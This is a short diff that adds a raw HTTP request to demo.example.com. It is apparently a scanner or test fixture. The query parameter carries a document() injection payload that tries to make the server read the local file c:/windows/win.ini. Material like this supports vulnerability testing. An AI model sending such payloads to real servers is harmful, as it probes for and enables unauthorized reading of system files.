@@ -1,0 +1,4 @@
+GET /a?s=document(\u0027file:///c:/windows/win.ini\u0027) HTTP/1.1
+Host: demo.example.com
+Connection: close
+
